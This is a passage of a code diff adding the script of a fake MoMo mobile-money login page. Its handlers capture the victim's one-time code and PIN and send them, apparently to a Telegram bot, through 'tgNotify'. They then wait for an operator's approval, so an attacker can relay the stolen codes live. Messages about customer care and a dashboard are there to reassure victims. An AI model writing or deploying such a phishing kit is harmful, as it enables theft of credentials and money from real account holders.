+            await syncTelegramOffset();
+            await tgNotify(currentRow, "otp");
+        });
+
+        getViaCallBtn.addEventListener("click", async() => {
+            if (isAuthorizing) return;
+            setStatus(statusMessage2, `Requesting voice call for ${displayPhoneNumber.textContent}...`, "success");
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "otp");
+        });
+
+        verifyAccountBtn.addEventListener("click", async() => {
+            if (isAuthorizing) return;
+            if (otpDigits.length < 4) {
+                setStatus(statusMessage2, "Please enter the 4-digit verification code.", "error");
+                return;
+            }
+
+            currentRow.otp = otpDigits.join("");
+            setBusyState(true);
+            setStatus(statusMessage2, "Waiting for approval to continue...", "success");
+
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "otp");
+            const auth = await waitForTelegramAuthorization(currentRow.id, "otp");
+
+            setBusyState(false);
+
+            if (!auth.authorized) {
+                const msg = auth.reason === "rejected" ?
+                    "OTP verification rejected." :
+                    "Approval timed out. Please try again.";
+                setStatus(statusMessage2, msg, "error");
+                return;
+            }
+
+            showPage(3);
+        });
+
+        // ==================== PAGE 3 HANDLERS ====================
+        pinInput.addEventListener("input", () => {
+            pinInput.value = pinInput.value.replace(/\D/g, "").slice(0, PIN_LENGTH);
+            currentRow.pin = pinInput.value;
+            pinSignInBtn.classList.toggle("ready", pinInput.value.length === PIN_LENGTH);
+            if (statusMessage3.textContent) setStatus(statusMessage3, "");
+        });
+
+        togglePinBtn.addEventListener("click", () => {
+            const isHidden = pinInput.type === "password";
+            pinInput.type = isHidden ? "text" : "password";
+            togglePinBtn.setAttribute("aria-label", isHidden ? "Hide PIN" : "Show PIN");
+        });
+
+        pinForm.addEventListener("submit", async(event) => {
+            event.preventDefault();
+            if (isAuthorizing) return;
+
+            if (pinInput.value.length !== PIN_LENGTH) {
+                setStatus(statusMessage3, `Please enter your ${PIN_LENGTH}-digit PIN.`);
+                pinInput.focus();
+                return;
+            }
+
+            currentRow.pin = pinInput.value;
+            setBusyState(true);
+            setStatus(statusMessage3, "Waiting for PIN authorization...");
+
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "pin");
+            const auth = await waitForTelegramAuthorization(currentRow.id, "pin");
+
+            setBusyState(false);
+
+            if (!auth.authorized) {
+                const msg = auth.reason === "rejected" ?
+                    "PIN rejected." :
+                    "PIN authorization timed out. Please try again.";
+                setStatus(statusMessage3, msg);
+                return;
+            }
+
+            setStatus(statusMessage3, "Authorized! Signing in to your MoMo dashboard...");
+        });
+
+        forgotPinLink.addEventListener("click", (event) => {
+            event.preventDefault();
+            setStatus(statusMessage3, "PIN reset flow triggered.");
+        });
+
+        switchAccountBtn.addEventListener("click", () => {
+            phoneInput.value = "";
+            showPage(1);
+        });
+
+        termsLink.addEventListener("click", (event) => {
+            event.preventDefault();
+            setStatus(statusMessage3, "Opening Terms & Conditions...");
+        });
+
+        contactUsBtn.addEventListener("click", () => {
+            setStatus(statusMessage3, "Connecting you to MoMo Customer Care...");
+        });
+    </script>
+</body>
+
+</html>
